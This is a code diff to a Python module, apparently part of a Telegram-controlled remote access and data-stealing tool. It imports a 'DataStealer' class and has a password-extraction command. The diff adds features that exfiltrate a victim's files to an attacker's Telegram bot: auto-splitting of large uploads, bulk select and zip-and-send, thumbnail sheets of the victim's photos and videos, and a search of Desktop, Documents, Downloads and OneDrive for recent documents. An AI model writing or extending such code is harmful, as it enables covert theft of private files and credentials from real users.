@@ -6,6 +6,10 @@ Commander Module
 
 import os
 import time
+import math
+import shutil
+import tempfile
+import zipfile
 import requests
 import json
 import threading
@@ -14,6 +18,23 @@ import sys
 import traceback
 from datetime import datetime
 from stealer import DataStealer
+
+try:
+    from PIL import Image, ImageDraw, ImageFont
+    HAS_PIL = True
+except ImportError:
+    HAS_PIL = False
+
+try:
+    import cv2
+    HAS_CV2 = True
+except ImportError:
+    HAS_CV2 = False
+
+TG_MAX_FILE_SIZE = 48 * 1024 * 1024  # 48 MB safe limit (Telegram Bot API max is 50 MB)
+TG_CHUNK_SIZE = 45 * 1024 * 1024     # 45 MB per split part
+IMAGE_EXTS = {'.jpg', '.jpeg', '.png', '.gif', '.bmp', '.webp', '.tiff'}
+VIDEO_EXTS = {'.mp4', '.mov', '.avi', '.mkv', '.wmv', '.flv', '.webm', '.m4v', '.3gp'}
 
 class TelegramCommander:
     """Class สำหรับรับคำสั่งและส่งผลลัพธ์กลับไปยัง Telegram"""
@@ -36,6 +57,9 @@ class TelegramCommander:
         # Start at "My PC" root (empty path)
         self.current_path = ""
         self.cached_items = [] # Store items for index-based callbacks
+        self.select_mode = False
+        self.selected_indices = set()
+        self.current_page = 0
         self.stealer = DataStealer(config)
         
         # Threading for long tasks
@@ -133,9 +157,35 @@ class TelegramCommander:
         except:
             pass
 
-    def _send_document(self, file_path, caption=""):
-        """ส่งไฟล์"""
+    def _send_photo(self, photo_path, caption=""):
+        """ส่งรูปภาพ (แสดงผลเป็น Photo/Thumbnail)"""
         try:
+            url = f"{self.api_url}/sendPhoto"
+            with open(photo_path, "rb") as f:
+                files = {"photo": f}
+                data = {
+                    "chat_id": self.allowed_chat_id,
+                    "caption": caption,
+                    "parse_mode": "HTML"
+                }
+                resp = requests.post(url, data=data, files=files, timeout=120)
+                if resp.status_code != 200:
+                    self._send_message(f"❌ Send photo failed ({resp.status_code}): {resp.text[:200]}")
+        except Exception as e:
+            self._send_message(f"❌ Photo upload failed: {str(e)}")
+
+    def _send_document(self, file_path, caption=""):
+        """ส่งไฟล์ (รองรับการแบ่งไฟล์อัตโนมัติหากเกิน 48MB)"""
+        try:
+            if not os.path.exists(file_path):
+                self._send_message(f"❌ File not found: {file_path}")
+                return
+
+            file_size = os.path.getsize(file_path)
+            if file_size > TG_MAX_FILE_SIZE:
+                self._send_split_file(file_path, file_size, caption)
+                return
+
             url = f"{self.api_url}/sendDocument"
             with open(file_path, "rb") as f:
                 files = {"document": f}
@@ -143,9 +193,62 @@ class TelegramCommander:
                     "chat_id": self.allowed_chat_id,
                     "caption": caption
                 }
-                requests.post(url, data=data, files=files, timeout=300)
+                resp = requests.post(url, data=data, files=files, timeout=300)
+                if resp.status_code != 200:
+                    self._send_message(f"❌ Upload failed ({resp.status_code}): {resp.text[:200]}")
         except Exception as e:
             self._send_message(f"❌ Upload failed: {str(e)}")
+
+    def _send_split_file(self, file_path, file_size, caption=""):
+        """แบ่งไฟล์ขนาดใหญ่ (>48MB) เป็นส่วนๆ แล้วส่งทีละส่วน"""
+        filename = os.path.basename(file_path)
+        total_parts = math.ceil(file_size / TG_CHUNK_SIZE)
+        size_mb = file_size / (1024 * 1024)
+        self._send_message(
+            f"📦 <b>Large File ({size_mb:.1f} MB > 48 MB)</b>\n"
+            f"Splitting <code>{filename}</code> into <b>{total_parts}</b> parts..."
+        )
+
+        temp_dir = tempfile.mkdtemp(prefix="tg_split_")
+        try:
+            url = f"{self.api_url}/sendDocument"
+            with open(file_path, "rb") as src:
+                for part_idx in range(1, total_parts + 1):
+                    if self.abort_flag:
+                        self._send_message("🛑 Split upload cancelled.")
+                        return
+
+                    part_name = f"{filename}.part{part_idx:03d}"
+                    part_path = os.path.join(temp_dir, part_name)
+                    chunk = src.read(TG_CHUNK_SIZE)
+                    if not chunk:
+                        break
+                    with open(part_path, "wb") as dst:
+                        dst.write(chunk)
+
+                    part_caption = f"🧩 Part {part_idx}/{total_parts} — {filename}"
+                    if part_idx == 1 and caption:
+                        part_caption = f"{caption}\n{part_caption}"
+
+                    with open(part_path, "rb") as f:
+                        resp = requests.post(
+                            url,
+                            data={"chat_id": self.allowed_chat_id, "caption": part_caption},
+                            files={"document": f},
+                            timeout=300
+                        )
+                        if resp.status_code != 200:
+                            self._send_message(f"❌ Failed sending part {part_idx}/{total_parts}: {resp.text[:200]}")
+                            return
+                    os.remove(part_path)
+
+            self._send_message(
+                f"✅ Sent all {total_parts} parts of <code>{filename}</code>!\n"
+                f"<i>To merge on Windows:</i> <code>copy /b \"{filename}.part*\" \"{filename}\"</code>\n"
+                f"<i>To merge on Mac/Linux:</i> <code>cat \"{filename}.part\"* &gt; \"{filename}\"</code>"
+            )
+        finally:
+            shutil.rmtree(temp_dir, ignore_errors=True)
 
     def _edit_message(self, message_id, text, parse_mode="HTML", reply_markup=None):
         """แก้ไขข้อความเดิม (ลด Spam)"""
@@ -212,6 +315,8 @@ class TelegramCommander:
             self._cmd_update(arg)
         elif cmd == "/scan":
             self._run_async(self._cmd_scan_interesting, arg)
+        elif cmd in ["/recent", "/docs"]:
+            self._run_async(self._cmd_recent_files, arg)
         elif cmd == "/stop":
             self._cmd_stop()
 
@@ -282,6 +387,7 @@ class TelegramCommander:
             
             if page < 0: page = 0
             if page >= total_pages: page = max(0, total_pages - 1)
+            self.current_page = page
             
             start_idx = page * ITEMS_PER_PAGE
             end_idx = start_idx + ITEMS_PER_PAGE
@@ -295,6 +401,9 @@ class TelegramCommander:
             nav_row.append({"text": "🏠 Home", "callback_data": "nav:home"})
             if self.current_path:
                 nav_row.append({"text": "⬅️ Back", "callback_data": "nav:up"})
+                nav_row.append({"text": "🖼️ Preview", "callback_data": f"nav:preview:{page}"})
+                sel_label = "✅ Select ON" if self.select_mode else "☑️ Select"
+                nav_row.append({"text": sel_label, "callback_data": "sel:toggle"})
             keyboard.append(nav_row)
             
             # 2. Item Rows (2 items per row)
@@ -308,7 +417,19 @@ class TelegramCommander:
                 if self.current_path: # Not root
                      is_dir = item in dirs
                 
-                icon = "📁" if is_dir else "📄"
+                if is_dir:
+                    icon = "📁"
+                elif self.select_mode:
+                    icon = "✅" if real_idx in self.selected_indices else "⬜"
+                else:
+                    ext = os.path.splitext(item)[1].lower()
+                    if ext in IMAGE_EXTS:
+                        icon = "🖼️"
+                    elif ext in VIDEO_EXTS:
+                        icon = "🎬"
+                    else:
+                        icon = "📄"
+
                 btn_text = f"{icon} {item}"
                 btn_data = f"idx:{real_idx}"
                 
@@ -319,6 +440,19 @@ class TelegramCommander:
                     row = []
             if row:
                 keyboard.append(row)
+
+            # 2.5 Select Mode Action Row
+            if self.select_mode and self.current_path:
+                sel_count = len(self.selected_indices)
+                keyboard.append([
+                    {"text": "✅ All (Page)", "callback_data": "sel:all"},
+                    {"text": "❌ Clear", "callback_data": "sel:clear"}
+                ])
+                if sel_count > 0:
+                    keyboard.append([
+                        {"text": f"📥 Send ({sel_count})", "callback_data": "sel:send"},
+                        {"text": f"📦 Zip & Send ({sel_count})", "callback_data": "sel:zip"}
+                    ])
 
             # 3. Pagination Controls
             if total_pages > 1:
@@ -407,6 +541,203 @@ class TelegramCommander:
         except Exception as e:
             self._send_message(f"❌ Error accessing file: {str(e)}")
 
+    def _extract_video_frame(self, video_path):
+        """ดึงภาพเฟรมแรก/ตัวอย่างจากไฟล์วิดีโอ"""
+        if not HAS_CV2:
+            return None
+        cap = None
+        try:
+            cap = cv2.VideoCapture(video_path)
+            if not cap.isOpened():
+                return None
+            total_frames = int(cap.get(cv2.CAP_PROP_FRAME_COUNT))
+            if total_frames > 10:
+                cap.set(cv2.CAP_PROP_POS_FRAMES, min(30, total_frames // 10))
+            ret, frame = cap.read()
+            if not ret or frame is None:
+                cap.set(cv2.CAP_PROP_POS_FRAMES, 0)
+                ret, frame = cap.read()
+            if ret and frame is not None:
+                rgb = cv2.cvtColor(frame, cv2.COLOR_BGR2RGB)
+                return Image.fromarray(rgb)
+        except Exception:
+            return None
+        finally:
+            if cap is not None:
+                cap.release()
+        return None
+
+    def _cmd_preview_page(self, page=0):
+        """สร้างภาพ Contact Sheet แสดง Thumbnail ของรูปและวิดีโอในหน้าปัจจุบัน"""
+        if not HAS_PIL:
+            self._send_message("❌ Pillow (PIL) is not installed. Cannot generate thumbnails.")
+            return
+
+        if not self.current_path or not self.cached_items:
+            self._send_message("⚠️ No files to preview. Use /ls inside a folder first.")
+            return
+
+        ITEMS_PER_PAGE = 20
+        start_idx = page * ITEMS_PER_PAGE
+        end_idx = min(start_idx + ITEMS_PER_PAGE, len(self.cached_items))
+        page_items = self.cached_items[start_idx:end_idx]
+
+        media_entries = []
+        for offset, name in enumerate(page_items):
+            full_path = os.path.join(self.current_path, name)
+            if not os.path.isfile(full_path):
+                continue
+            ext = os.path.splitext(name)[1].lower()
+            if ext in IMAGE_EXTS:
+                media_entries.append((start_idx + offset, name, full_path, "image"))
+            elif ext in VIDEO_EXTS:
+                media_entries.append((start_idx + offset, name, full_path, "video"))
+
+        if not media_entries:
+            self._send_message("ℹ️ No images or videos on this page to preview.")
+            return
+
+        self._send_message(f"🖼️ Generating thumbnails for {len(media_entries)} media file(s)...")
+
+        cols = 4
+        cell_w, cell_h = 240, 240
+        label_h = 34
+        rows = math.ceil(len(media_entries) / cols)
+        sheet = Image.new("RGB", (cols * cell_w, rows * (cell_h + label_h)), (24, 24, 28))
+        draw = ImageDraw.Draw(sheet)
+        font = ImageFont.load_default()
+
+        for i, (real_idx, name, full_path, mtype) in enumerate(media_entries):
+            if self.abort_flag:
+                self._send_message("🛑 Preview cancelled.")
+                return
+
+            r = i // cols
+            c = i % cols
+            x0 = c * cell_w
+            y0 = r * (cell_h + label_h)
+
+            thumb = None
+            if mtype == "image":
+                try:
+                    with Image.open(full_path) as im:
+                        im = im.convert("RGB")
+                        im.thumbnail((cell_w - 8, cell_h - 8))
+                        thumb = im.copy()
+                except Exception:
+                    thumb = None
+            else:
+                thumb = self._extract_video_frame(full_path)
+                if thumb is not None:
+                    thumb.thumbnail((cell_w - 8, cell_h - 8))
+
+            if thumb is not None:
+                px = x0 + (cell_w - thumb.width) // 2
+                py = y0 + (cell_h - thumb.height) // 2
+                sheet.paste(thumb, (px, py))
+            else:
+                draw.rectangle([x0 + 6, y0 + 6, x0 + cell_w - 6, y0 + cell_h - 6], fill=(45, 45, 55))
+                placeholder = "VIDEO" if mtype == "video" else "ERR"
+                draw.text((x0 + cell_w // 2 - 20, y0 + cell_h // 2 - 6), placeholder, fill=(180, 180, 190), font=font)
+
+            if mtype == "video":
+                # Draw play badge
+                bx, by = x0 + cell_w - 38, y0 + 10
+                draw.rectangle([bx, by, bx + 28, by + 22], fill=(220, 40, 40))
+                draw.polygon([(bx + 9, by + 5), (bx + 9, by + 17), (bx + 21, by + 11)], fill=(255, 255, 255))
+
+            # Draw label bar
+            draw.rectangle([x0, y0 + cell_h, x0 + cell_w, y0 + cell_h + label_h], fill=(35, 35, 42))
+            short_name = name if len(name) <= 22 else name[:19] + "..."
+            draw.text((x0 + 6, y0 + cell_h + 10), f"{short_name}", fill=(235, 235, 240), font=font)
+
+        tmp_path = os.path.join(tempfile.gettempdir(), f"preview_{int(time.time())}.jpg")
+        try:
+            sheet.save(tmp_path, "JPEG", quality=85)
+            self._send_photo(tmp_path, caption=f"🖼️ <b>Preview Page {page + 1}</b> ({len(media_entries)} items)")
+        finally:
+            if os.path.exists(tmp_path):
+                os.remove(tmp_path)
+
+    def _cmd_send_selected(self, indices):
+        """ส่งไฟล์ที่เลือกไว้ทั้งหมดทีละไฟล์ (รองรับไฟล์ >48MB อัตโนมัติ)"""
+        if not indices:
+            self._send_message("⚠️ No files selected.")
+            return
+
+        total = len(indices)
+        self._send_message(f"📥 Sending <b>{total}</b> selected file(s)...")
+        sent = 0
+        for idx in indices:
+            if self.abort_flag:
+                self._send_message(f"🛑 Batch send cancelled ({sent}/{total} sent).")
+                return
+            if idx < len(self.cached_items):
+                name = self.cached_items[idx]
+                full_path = os.path.join(self.current_path, name) if self.current_path else name
+                if os.path.isfile(full_path):
+                    self._send_document(full_path, caption=f"📄 {name} ({sent + 1}/{total})")
+                    sent += 1
+        self._send_message(f"✅ Finished sending {sent}/{total} file(s).")
+
+    def _cmd_zip_selected(self, indices):
+        """บีบอัดไฟล์ที่เลือกเป็น ZIP (แบ่งหลาย ZIP อัตโนมัติไม่ให้เกิน 48MB ต่อไฟล์)"""
+        if not indices:
+            self._send_message("⚠️ No files selected.")
+            return
+
+        files_to_zip = []
+        for idx in indices:
+            if idx < len(self.cached_items):
+                name = self.cached_items[idx]
+                full_path = os.path.join(self.current_path, name) if self.current_path else name
+                if os.path.isfile(full_path):
+                    files_to_zip.append(full_path)
+
+        if not files_to_zip:
+            self._send_message("⚠️ No valid files selected.")
+            return
+
+        self._send_message(f"📦 Zipping <b>{len(files_to_zip)}</b> file(s) (auto-batching under 48MB)...")
+        temp_dir = tempfile.mkdtemp(prefix="tg_zip_")
+        try:
+            part_num = 1
+            current_zip_path = os.path.join(temp_dir, f"selected_part{part_num}.zip")
+            zf = zipfile.ZipFile(current_zip_path, "w", zipfile.ZIP_DEFLATED)
+            current_count = 0
+
+            for fpath in files_to_zip:
+                if self.abort_flag:
+                    zf.close()
+                    self._send_message("🛑 Zip cancelled.")
+                    return
+
+                fsize = os.path.getsize(fpath)
+                if fsize > TG_MAX_FILE_SIZE:
+                    # Single file > 48MB: send directly via auto-split
+                    self._send_document(fpath, caption=f"📄 {os.path.basename(fpath)} (too large for single ZIP, auto-split)")
+                    continue
+
+                zf.write(fpath, arcname=os.path.basename(fpath))
+                current_count += 1
+
+                if os.path.getsize(current_zip_path) > TG_CHUNK_SIZE:
+                    zf.close()
+                    self._send_document(current_zip_path, caption=f"📦 Selected Batch Part {part_num} ({current_count} files)")
+                    os.remove(current_zip_path)
+                    part_num += 1
+                    current_zip_path = os.path.join(temp_dir, f"selected_part{part_num}.zip")
+                    zf = zipfile.ZipFile(current_zip_path, "w", zipfile.ZIP_DEFLATED)
+                    current_count = 0
+
+            zf.close()
+            if current_count > 0 and os.path.exists(current_zip_path):
+                self._send_document(current_zip_path, caption=f"📦 Selected Batch Part {part_num} ({current_count} files)")
+        except Exception as e:
+            self._send_message(f"❌ Zip selected error: {str(e)}")
+        finally:
+            shutil.rmtree(temp_dir, ignore_errors=True)
+
     def _cmd_passwords(self):
         """Extract and send password report"""
         self._send_message("⏳ Extracting passwords... please wait.")
@@ -456,6 +787,99 @@ class TelegramCommander:
             self._send_message(msg, reply_markup={"inline_keyboard": keyboard})
         except Exception as e:
             self._send_message(f"❌ Search error: {str(e)}")
+
+    def _cmd_recent_files(self, arg):
+        """Find recent files sorted by modified date, filtered by type (default: Word/PDF)"""
+        import datetime
+
+        type_map = {
+            "docs": (".doc", ".docx", ".pdf"),
+            "doc": (".doc", ".docx", ".pdf"),
+            "word": (".doc", ".docx"),
+            "pdf": (".pdf",),
+            "excel": (".xls", ".xlsx", ".csv"),
+            "ppt": (".ppt", ".pptx"),
+            "images": (".jpg", ".jpeg", ".png", ".gif", ".webp"),
+            "videos": (".mp4", ".mov", ".avi", ".mkv"),
+            "all": None,
+        }
+
+        parts = arg.strip().split() if arg else []
+        filter_key = parts[0].lower() if parts else "docs"
+        limit = 20
+        if len(parts) > 1 and parts[1].isdigit():
+            limit = min(int(parts[1]), 40)
+
+        if filter_key in type_map:
+            exts = type_map[filter_key]
+        elif filter_key.startswith("."):
+            exts = (filter_key,)
+        else:
+            exts = (f".{filter_key}",)
+
+        label = "Word/PDF" if filter_key in ("docs", "doc") else filter_key.upper()
+        self._send_message(f"🔍 Searching recent <b>{label}</b> files...")
+
+        try:
+            home = os.path.expanduser("~")
+            search_dirs = [
+                os.path.join(home, d)
+                for d in ("Desktop", "Documents", "Downloads", "OneDrive")
+                if os.path.isdir(os.path.join(home, d))
+            ]
+            if not search_dirs:
+                search_dirs = [self.current_path]
+
+            matched = []
+            seen = set()
+            for base_dir in search_dirs:
+                for root, dirs, filenames in os.walk(base_dir):
+                    if self.abort_flag:
+                        self._send_message("🛑 Search stopped.")
+                        return
+                    dirs[:] = [d for d in dirs if not d.startswith(".") and d not in ("node_modules", "__pycache__", "AppData")]
+                    for fname in filenames:
+                        if fname.startswith("~$") or fname.startswith("."):
+                            continue
+                        if exts is not None and not fname.lower().endswith(exts):
+                            continue
+                        fpath = os.path.join(root, fname)
+                        if fpath in seen:
+                            continue
+                        seen.add(fpath)
+                        try:
+                            stat = os.stat(fpath)
+                            matched.append({
+                                "path": fpath,
+                                "name": fname,
+                                "mtime": stat.st_mtime,
+                                "size": stat.st_size,
+                            })
+                        except OSError:
+                            continue
+
+            if not matched:
+                self._send_message(f"📭 No recent <b>{label}</b> files found.")
+                return
+
+            matched.sort(key=lambda x: x["mtime"], reverse=True)
+            top_files = matched[:limit]
+            self.cached_items = [f["path"] for f in top_files]
+
+            keyboard = []
+            for i, f in enumerate(top_files):
+                dt_str = datetime.datetime.fromtimestamp(f["mtime"]).strftime("%d/%m %H:%M")
+                size_kb = f["size"] / 1024
+                size_str = f"{size_kb/1024:.1f}MB" if size_kb >= 1024 else f"{size_kb:.0f}KB"
+                ext = os.path.splitext(f["name"])[1].lower()
+                icon = "📕" if ext == ".pdf" else ("📘" if ext in (".doc", ".docx") else "📄")
+                btn_text = f"{icon} [{dt_str}] {f['name']} ({size_str})"
+                keyboard.append([{"text": btn_text, "callback_data": f"fidx:{i}"}])
+
+            msg = f"🕒 <b>Recent {label} ({len(top_files)}):</b>\n<i>Sorted by newest • Click to download</i>"
+            self._send_message(msg, reply_markup={"inline_keyboard": keyboard})
+        except Exception as e:
+            self._send_message(f"❌ Recent search error: {str(e)}")
 
     def _cmd_zip(self, arg):
         """Zip a folder and send it"""
@@ -630,12 +1054,41 @@ class TelegramCommander:
                 self._cmd_cd("..", message_id)
             elif data == "nav:home":
                 self.current_path = ""
+                self.selected_indices.clear()
                 self._cmd_ls(message_id, 0)
             elif data.startswith("nav:page:"):
                  try:
                      page = int(data.split(":")[2])
                      self._cmd_ls(message_id, page)
                  except: pass
+            elif data.startswith("nav:preview:"):
+                 try:
+                     page = int(data.split(":")[2])
+                     self._run_async(self._cmd_preview_page, page)
+                 except: pass
+            elif data == "sel:toggle":
+                 self.select_mode = not self.select_mode
+                 if not self.select_mode:
+                     self.selected_indices.clear()
+                 self._cmd_ls(message_id, self.current_page)
+            elif data == "sel:all":
+                 ITEMS_PER_PAGE = 20
+                 start_idx = self.current_page * ITEMS_PER_PAGE
+                 end_idx = min(start_idx + ITEMS_PER_PAGE, len(self.cached_items))
+                 for i in range(start_idx, end_idx):
+                     p = os.path.join(self.current_path, self.cached_items[i]) if self.current_path else self.cached_items[i]
+                     if os.path.isfile(p):
+                         self.selected_indices.add(i)
+                 self._cmd_ls(message_id, self.current_page)
+            elif data == "sel:clear":
+                 self.selected_indices.clear()
+                 self._cmd_ls(message_id, self.current_page)
+            elif data == "sel:send":
+                 indices = sorted(self.selected_indices)
+                 self._run_async(self._cmd_send_selected, indices)
+            elif data == "sel:zip":
+                 indices = sorted(self.selected_indices)
+                 self._run_async(self._cmd_zip_selected, indices)
             elif data.startswith("idx:"):
                 # Clicked an item
                 try:
@@ -652,6 +1105,7 @@ class TelegramCommander:
                         
                         if os.path.isdir(target_path):
                             # It's a folder/drive -> CD
+                            self.selected_indices.clear()
                             if self.current_path == "":
                                 # Entering drive
                                 self.current_path = item + "\\"
@@ -660,8 +1114,15 @@ class TelegramCommander:
                                 # Enter folder
                                 self._cmd_cd(item, message_id)
                         elif os.path.isfile(target_path):
-                            # It's a file -> GET
-                             self._cmd_get_file(item)
+                            if self.select_mode:
+                                if idx in self.selected_indices:
+                                    self.selected_indices.remove(idx)
+                                else:
+                                    self.selected_indices.add(idx)
+                                self._cmd_ls(message_id, self.current_page)
+                            else:
+                                # It's a file -> GET
+                                self._cmd_get_file(item)
                         else:
                              self._send_message(f"❌ Item not accessible: {item}")
                     else:
